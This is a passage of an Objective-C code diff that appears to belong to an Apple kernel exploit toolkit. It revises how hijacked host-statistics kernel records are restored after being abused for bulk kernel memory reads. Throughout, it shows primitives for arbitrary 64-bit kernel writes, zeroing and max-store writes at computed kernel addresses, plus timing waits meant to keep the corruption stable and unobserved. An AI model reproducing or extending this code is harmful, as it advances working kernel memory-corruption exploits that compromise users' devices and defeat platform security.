+                        _bulkReadControl + kHostStatsLastAccessOffset
+                                   error:&restoreError];
+                restored = ok && restored;
+            } else {
+                restored = [self restoreHostStatsRecordWithoutObserver:
+                    _bulkReadControl original:_bulkReadOriginalData
+                    count:_profile->bulkReadCount
+                    phase:@"primary" error:&restoreError] && restored;
+            }
+        }
+        if (_bulkReadAckControl != 0) {
+            if (_bulkReadAckPointerUncertain ||
+                _bulkReadAckCurrentData != _bulkReadAckOriginalData) {
+                restored = [self restoreHostStatsRecordWithoutObserver:
+                    _bulkReadAckControl original:_bulkReadAckOriginalData
+                    count:_profile->bulkReadAckCount
+                    phase:@"ack" error:&restoreError] && restored;
+            } else {
+                BOOL ok =
+                    [self zero64AtAddress:
+                        _bulkReadAckControl + kHostStatsCurrentOffset
+                                   error:&restoreError] &&
+                    [self zero64AtAddress:
+                        _bulkReadAckControl + kHostStatsLastAccessOffset
+                                   error:&restoreError];
+                restored = ok && restored;
+            }
         }
         _bulkReadSessionActive = NO;
         _bulkReadAckReady = NO;
@@ -5917,13 +6210,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             _bulkReadBufferedLogging = NO;
             [_transport endBufferedJournal];
         }
-        if (!directRestore) {
+        if (!restored) {
             return [self fail:[NSString stringWithFormat:
                 @"bulk partial-session restore failed: %@",
-                directError.localizedDescription ?: @"unknown"]
+                restoreError.localizedDescription ?: @"unknown"]
                          code:86 error:error];
         }
-        [self emit:@"KBULK END partial=1 pointer_restored=1 ack_ready=0"];
+        [self emit:@"KBULK END partial=1 record_restored=1 ack_ready=0"];
         return YES;
     }
 
@@ -5950,10 +6243,25 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                            phase:@"restore"
                                            error:&restoreError];
     if (!restored) {
-        return [self fail:[NSString stringWithFormat:
-            @"bulk data-pointer restore failed: %@",
-            restoreError.localizedDescription ?: @"unknown"]
-                         code:86 error:error];
+        // Fall back to an unobserved, count-gated restore so the primary
+        // record is never left with count = 0 or a cleared pointer.
+        NSError *fallbackError = nil;
+        BOOL fallback = [self restoreHostStatsRecordWithoutObserver:
+            _bulkReadControl original:_bulkReadOriginalData
+            count:_profile->bulkReadCount phase:@"primary-fallback"
+            error:&fallbackError];
+        if (!fallback) {
+            return [self fail:[NSString stringWithFormat:
+                @"bulk data-pointer restore failed: %@; fallback failed: %@",
+                restoreError.localizedDescription ?: @"unknown",
+                fallbackError.localizedDescription ?: @"unknown"]
+                             code:86 error:error];
+        }
+        _bulkReadCurrentData = _bulkReadOriginalData;
+        _bulkReadPointerUncertain = NO;
+        [self emit:[NSString stringWithFormat:
+            @"KBULK PRIMARY_FALLBACK after=%@",
+            restoreError.localizedDescription ?: @"unknown"]];
     }
 
     BOOL ackRestored = YES;
@@ -5961,32 +6269,66 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWModelLoadResult *ackRestoreMax = nil;
     if (_bulkReadAckPointerUncertain ||
         _bulkReadAckCurrentData != _bulkReadAckOriginalData) {
+        const BOOL composed = UsesComposedExactWrite(_profile);
         const BOOL monotonic = !_bulkReadAckPointerUncertain &&
             _bulkReadAckOriginalData > _bulkReadAckCurrentData;
+        const uint64_t ackDataField =
+            _bulkReadAckControl + kHostStatsDataOffset;
         _bulkReadAckPointerUncertain = YES;
-        if (monotonic) {
-            ackRestored = [self write64MaxAtAddress:
-                _bulkReadAckControl + 0x18
-                                                value:_bulkReadAckOriginalData
-                                           loadResult:&ackRestoreMax
-                                                error:&restoreError];
-            if (ackRestored && _profile->zeroMapCount == 2) {
-                // This cache cannot acknowledge its own pointer. Only H18's
-                // asynchronous carrier needs the measured visibility bound.
+        ackRestored = !composed ||
+            [self zeroHostStatsCount:_bulkReadAckControl error:&restoreError];
+        if (ackRestored) {
+            if (monotonic) {
+                // A max store keeps the pointer valid before and after.  With
+                // count = 0 no caller consumes it until count is published.
+                ackRestored = [self write64MaxAtAddress:ackDataField
+                    value:_bulkReadAckOriginalData loadResult:&ackRestoreMax
+                    error:&restoreError];
+            } else if (composed) {
+                ackRestored = [self bootstrapWrite64AtAddress:ackDataField
+                    value:_bulkReadAckOriginalData
+                    zeroLoadResult:&ackRestoreZero
+                    maxLoadResult:&ackRestoreMax error:&restoreError];
+            } else {
+                ackRestored = [self write64AtAddress:ackDataField
+                    value:_bulkReadAckOriginalData error:&restoreError];
+            }
+        }
+        if (ackRestored && composed) {
+            if (_profile->zeroMapCount == 2) {
+                // This cache cannot acknowledge its own pointer.  Keep count
+                // at zero for the measured H18 visibility bound so the pointer
+                // store lands before count is published again.
                 usleep(1200 * 1000);
             }
-        } else if (UsesComposedExactWrite(_profile) &&
-                   _profile->zeroMapCount == 1) {
-            ackRestored = [self bootstrapWrite64AtAddress:
-                _bulkReadAckControl + 0x18
-                                                   value:_bulkReadAckOriginalData
-                                          zeroLoadResult:&ackRestoreZero
-                                           maxLoadResult:&ackRestoreMax
-                                                   error:&restoreError];
-        } else {
-            ackRestored = [self write64AtAddress:_bulkReadAckControl + 0x18
-                                           value:_bulkReadAckOriginalData
-                                           error:&restoreError];
+            ackRestored = [self restoreHostStatsCount:_bulkReadAckControl
+                                                count:_profile->bulkReadAckCount
+                                                error:&restoreError];
+            if (ackRestored) {
+                // Wait until the restored count is visible before the record
+                // is unfrozen; the pointer store above is older than count.
+                uint64_t countStart = mach_absolute_time();
+                BOOL countReady = NO;
+                while (ElapsedMilliseconds(countStart) <= 1500) {
+                    uint32_t words[kHostVMInfo64Count] = {0};
+                    mach_msg_type_number_t seenCount = 0;
+                    kern_return_t kr = HostStatisticsFill(
+                        _profile->bulkReadAckFlavor,
+                        _profile->bulkReadAckCount, 1, words, &seenCount);
+                    if (kr == KERN_SUCCESS &&
+                        seenCount == _profile->bulkReadAckCount) {
+                        countReady = YES;
+                        break;
+                    }
+                    usleep(1000);
+                }
+                if (!countReady) {
+                    ackRestored = NO;
+                    restoreError = [NSError errorWithDomain:KRWErrorDomain
+                        code:86 userInfo:@{NSLocalizedDescriptionKey:
+                            @"bulk acknowledgement count did not return"}];
+                }
+            }
         }
         if (ackRestored) {
             _bulkReadAckCurrentData = _bulkReadAckOriginalData;
